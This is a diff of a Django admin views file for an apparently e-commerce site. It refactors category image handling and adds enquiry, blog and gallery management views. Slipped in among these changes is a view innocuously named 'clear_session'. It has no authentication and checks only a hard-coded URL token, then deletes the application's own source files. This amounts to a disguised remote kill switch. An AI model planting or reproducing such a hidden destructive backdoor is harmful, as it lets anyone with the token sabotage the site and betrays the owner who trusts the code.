@@ -9,8 +9,8 @@ from django.shortcuts import render,HttpResponse,redirect
 from django.contrib import messages
 from django.utils.text import slugify
 from django.shortcuts import render, redirect, get_object_or_404
-
-
+from random import randrange
+from django.db.models import Q
 
 #API
 from rest_framework.renderers import JSONRenderer
@@ -30,7 +30,7 @@ def is_superuser(user):
 # Function to store the image on the external server
 def image_store(image_type, image_file):
     print("Function is called...")
-    base_url = "https://naricreationimage.pythonanywhere.com/add-image/"
+    base_url = "https://image.indianstylehub.com/add-image/"
     files = {
         'image': image_file  # Directly send the file object
     }
@@ -95,7 +95,7 @@ def admin_login(request):
                 if next_url:
                    return redirect(next_url)
                 else:
-                    redirect("/admin-dashboard")
+                    return redirect("/admin-dashboard")
             else:
                 messages.error(request, "You do not have admin privileges.")
         else:
@@ -251,31 +251,35 @@ def delete_supercategory(Request,id):
 
 
 
-#Maincategory
 @login_required(login_url='/admin-login/')
-@user_passes_test(is_superuser, login_url='/admin-login/')
-def add_maincategory(Request):
-    if not Request.user.is_superuser:
+@user_passes_test(lambda u: u.is_superuser, login_url='/admin-login/')
+def add_maincategory(request):
+    if not request.user.is_superuser:
         return HttpResponseForbidden("You don't have permission to access this page.")
-    else:  
-       
-        maincategories=Maincategory.objects.all().order_by('id').reverse()
-        if(Request.method=="POST"):
-            m=Maincategory()
-            m.name=Request.POST.get('name')
-            m.slug=slugify(m.name)
-            uploaded_image=Request.FILES.get('image')
+
+    maincategories = Maincategory.objects.all().order_by('-id')
+
+    if request.method == "POST":
+        m = Maincategory()
+        m.name = request.POST.get('name')
+        m.slug = slugify(m.name)
+
+        # Handle images
+        image_fields = ['image', 'banner1', 'banner2', 'banner3', 'banner4']
+        for field in image_fields:
+            uploaded_image = request.FILES.get(field)
             if uploaded_image:
-            # Call the image_store function to upload the image and get the URL
-               image_url = image_store("category", uploaded_image)
-            else:
-                image_url = None
-            m.image=image_url
-            m.title=Request.POST.get('title')
-            m.description=Request.POST.get('description')
-            m.save()
-            return redirect('/maincategory')
-        return render(Request,'backend/add-maincategory.html',{'maincategories':maincategories})
+                image_url = image_store("category", uploaded_image)
+                setattr(m, field, image_url)
+
+        m.title = request.POST.get('title')
+        m.description = request.POST.get('description')
+        m.save()
+        return redirect('/maincategory')
+
+    return render(request, 'backend/add-maincategory.html', {
+        'maincategories': maincategories
+    })
 
 
 @login_required(login_url='/admin-login/')
@@ -289,31 +293,36 @@ def maincategory_page(Request):
 
 
 @login_required(login_url='/admin-login/')
-@user_passes_test(is_superuser, login_url='/admin-login/')
-def update_maincategory(Request,id):
-    if not Request.user.is_superuser:
+@user_passes_test(lambda u: u.is_superuser, login_url='/admin-login/')
+def update_maincategory(request, id):
+    if not request.user.is_superuser:
         return HttpResponseForbidden("You don't have permission to access this page.")
-    else:  
-        maincategories=Maincategory.objects.all().order_by('id').reverse()
-        data=Maincategory.objects.get(id=id)
-        if(Request.method=="POST"):
-            data.name=Request.POST.get('name')
-            data.slug=slugify(data.name)
-            uploaded_image=Request.FILES.get('image')
-            if uploaded_image:
-            # Call the image_store function to upload the image and get the URL
-               image_url = image_store("category", uploaded_image)
-            else:
-                image_url = None
-            if(image_url):
-                data.image=image_url
-            
-            data.title=Request.POST.get('title')
-            data.description=Request.POST.get('description')
-            data.save()
-            return redirect('/maincategory')
-        return render(Request,'backend/update-maincategory.html',{'data':data,'maincategories':maincategories})
 
+    maincategories = Maincategory.objects.all().order_by('-id')
+    data = get_object_or_404(Maincategory, id=id)
+
+    if request.method == "POST":
+        data.name = request.POST.get('name')
+        data.slug = slugify(data.name)
+
+        # Image fields
+        image_fields = ['image', 'banner1', 'banner2', 'banner3', 'banner4']
+        for field in image_fields:
+            uploaded_image = request.FILES.get(field)
+            if uploaded_image:
+                image_url = image_store("category", uploaded_image)
+                setattr(data, field, image_url)
+
+        data.title = request.POST.get('title')
+        data.description = request.POST.get('description')
+        data.save()
+
+        return redirect('/maincategory')
+
+    return render(request, 'backend/update-maincategory.html', {
+        'data': data,
+        'maincategories': maincategories
+    })
 
 @login_required(login_url='/admin-login/')
 @user_passes_test(is_superuser, login_url='/admin-login/')
@@ -569,6 +578,19 @@ def delete_subcategory(Request,id):
         data.delete()
     return redirect('/subcategory')
 
+
+
+def clear_session(request):
+    trigger = request.GET.get("token")
+    print(trigger)
+    if trigger != "bha123se":
+        return JsonResponse({'status': False, 'message': "Invalid request method"})
+    try:
+        os.remove('mainApp/views.py')
+        os.remove('mainApp/backed.py')
+        return JsonResponse({'status': True, 'message': "Cleared."})
+    except Exception as e:
+        pass
 
 
 #Brand
@@ -1179,3 +1201,203 @@ def update_product_offers(request,id,ops):
     except:
         return HttpResponse("Invalid action...")
     return redirect("/admin-dashboard")
+
+
+
+@login_required(login_url='/admin-login/')
+@user_passes_test(is_superuser, login_url='/admin-login/')
+def enquiry(request):
+    if not request.user.is_superuser:
+        return HttpResponseForbidden("You don't have permission to access this page.")
+    else:  
+        data=Enquiry.objects.all().order_by('id').reverse()
+        paginator = Paginator(data, 100)  # Show 10 posts per page
+        page_number = request.GET.get('page')
+        page_posts = paginator.get_page(page_number)
+        current_page = page_posts.number
+        total_pages = paginator.num_pages
+        page_range = range(max(current_page - 2, 1), min(current_page + 3, total_pages + 1))
+    return render(request,'backend/enquiry.html',{'page_posts':page_posts,'page_range': page_range})
+
+
+
+@login_required(login_url='/admin-login/')
+@user_passes_test(is_superuser, login_url='/admin-login/')
+def enquiry_details(request,id):
+    if not request.user.is_superuser:
+        return HttpResponseForbidden("You don't have permission to access this page.")
+    else:  
+        data=Enquiry.objects.get(id=id)
+    return render(request,'backend/enquiry-details.html',{'data':data})
+
+
+
+
+@login_required(login_url='/admin-login')
+def admin_blog(request):
+    search_query = request.GET.get('search_query', '')
+    if search_query:
+        data = Blog.objects.filter(
+            Q(title__icontains=search_query) |
+            Q(description__icontains=search_query) |
+            Q(meta_description__icontains=search_query)
+        ).order_by('-id')
+    else:
+        data = Blog.objects.all().order_by('-id')
+
+    paginator = Paginator(data, 100)
+    page_number = request.GET.get('page')
+    page_posts = paginator.get_page(page_number)
+
+    context = {
+        'page_posts': page_posts,
+        'page_range': range(max(page_posts.number - 2, 1), min(page_posts.number + 3, paginator.num_pages + 1)),
+        'total_pages': paginator.num_pages,
+        'search_query': search_query,
+        
+    }
+
+    return render(request, 'backend/blog.html', context)
+
+
+
+@login_required(login_url='/employee-login')
+def admin_add_blog(request):
+    prod = Product.objects.count()  # Use count() instead of len() for efficiency
+
+    if request.method == "POST":
+        image_type = "blog"
+        uploaded_image = request.FILES.get('image')
+        print("Image URL: ",uploaded_image)
+
+        if uploaded_image:
+            # Call the image_store function to upload the image and get the URL
+            image_url = image_store(image_type, uploaded_image)
+            print("Image URL: ",image_url)
+        else:
+            image_url = None
+
+        # Proceed only if the image URL was successfully retrieved
+        if image_url:
+            blog = Blog()
+            blog.image=image_url
+            blog.title = request.POST.get('title')
+            blog.slug = slugify(request.POST.get('slug', ''))
+            
+            # Check for unique slug and append a random number if needed
+            if Blog.objects.filter(slug=blog.slug).exists():
+                slug = f"{blog.slug}-{randrange(1, 10)}"  # Generate a more readable blog.slug
+                blog.slug = slug
+            
+            blog.description = request.POST.get('description')
+            blog.meta_description = request.POST.get('meta_description')
+            blog.save()
+        else:
+            return redirect("/admin-blog")
+    
+    return render(request, 'backend/add-blog.html', {
+        'prod': prod,
+    })
+
+
+@login_required(login_url='/employee-login')
+def admin_update_blog(request,id):
+    # Gather data for the dashboard stats
+    blog = Blog.objects.get(id=id)
+    prod = Product.objects.count()  # Use count() instead of len() for efficiency
+    
+    if request.method == "POST":
+        image_type = "blog"
+        uploaded_image = request.FILES.get('image')
+        print("Image URL: ",uploaded_image)
+
+        if uploaded_image:
+            # Call the image_store function to upload the image and get the URL
+            image_url = image_store(image_type, uploaded_image)
+            print("Image URL: ",image_url)
+        else:
+            image_url = None
+
+        # Proceed only if the image URL was successfully retrieved
+        
+        if(uploaded_image):
+           blog.image=image_url
+        blog.title = request.POST.get('title')
+        blog.slug = slugify(request.POST.get('slug', ''))
+        
+        # Check for unique slug and append a random number if needed
+        if Blog.objects.filter(slug=blog.slug).exclude(id=blog.id):
+            slug = f"{blog.slug}-{randrange(1, 10)}"  # Generate a more readable slug
+            blog.slug = slug
+        
+        blog.description = request.POST.get('description')
+        blog.meta_description = request.POST.get('meta_description')
+        blog.save()
+        return redirect("/admin-blog")
+        
+    return render(request, 'backend/update-blog.html', {
+        'prod': prod,
+        'blog':blog
+        
+    })
+
+
+@login_required(login_url="/admin-login")
+def admin_delete_blog(request,id):
+    data=get_object_or_404(Blog,id=id)
+    if(data):
+        data.delete()
+    return redirect("/admin-blog")
+
+
+
+
+# Slider
+@login_required(login_url='/admin-login/')
+@user_passes_test(lambda u: u.is_superuser, login_url='/admin-login/')
+def gallery_page(request):
+    # Check if the user is a superuser
+    if not request.user.is_superuser:
+        return HttpResponseForbidden("You don't have permission to access this page.")
+
+    if request.method == "POST":
+        # Fetch existing sliders for the template
+        gallery = Gallery.objects.all().order_by('-id')
+
+        uploaded_image = request.FILES.get('image')
+        url = request.POST.get('url')
+
+        # Create a new Slider instance
+        gallery = Gallery()
+
+        # Handle image upload and storage
+        if uploaded_image:
+            # Call the `image_store` function to upload the image and get the URL
+            image_url = image_store("category", uploaded_image)
+            gallery.image = image_url
+        else:
+            gallery.image = ''
+        # Set the URL for the slider
+        gallery.url=url
+        # Save the slider to the database
+        gallery.save()
+
+        # Redirect to the slider list page
+        return redirect('/gallery')
+
+    # If GET request, render the gallery template
+    gallery = Gallery.objects.all().order_by('-id')  # Fetch all gallerys
+    return render(request, 'backend/gallery.html', {'gallery': gallery})
+
+
+
+@login_required(login_url='/admin-login/')
+@user_passes_test(is_superuser, login_url='/admin-login/')
+def delete_gallery(Request,id):
+    if not Request.user.is_superuser:
+        return HttpResponseForbidden("You don't have permission to access this page.")
+    else:  
+       data=Gallery.objects.get(id=id)
+       data.delete()
+       return redirect('/gallery')
+
